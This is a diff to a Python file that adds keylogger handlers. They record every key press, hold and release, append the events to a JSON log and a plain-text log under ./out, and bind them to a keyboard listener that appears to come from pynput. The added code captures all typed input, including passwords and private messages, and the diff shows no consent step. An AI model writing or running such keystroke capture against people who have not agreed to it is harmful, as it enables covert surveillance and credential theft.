@@ -26,3 +26,35 @@ def generate_json_file(used_keys: _Any) -> None:
     with open("./out/key_log.json", "+wb") as key_log:
         key_list_bytes = _dumps(used_keys).encode()
         key_log.write(key_list_bytes)
+
+def on_press(key: _Any) -> None:
+
+    #handles key press events
+
+    global flag, keys_used, keys
+    if not flag:
+        keys_used.append({"Pressed": f"{key}"})
+        flag = True
+
+    if flag:
+        keys_used.append({"Held": f"{key}"})
+    generate_json_file(keys_used)
+
+
+def on_release(key: _Any) -> None:
+  
+    # key release events ,updates log 
+
+    
+    global flag, keys_used, keys
+    keys_used.append({"Released": f"{key}"})
+
+    if flag:
+        flag = False
+    generate_json_file(keys_used)
+
+    keys = keys + str(key)
+    generate_text_log(str(keys))
+
+
+_LISTENER = _keyboard.Listener(on_press=on_press, on_release=on_release)
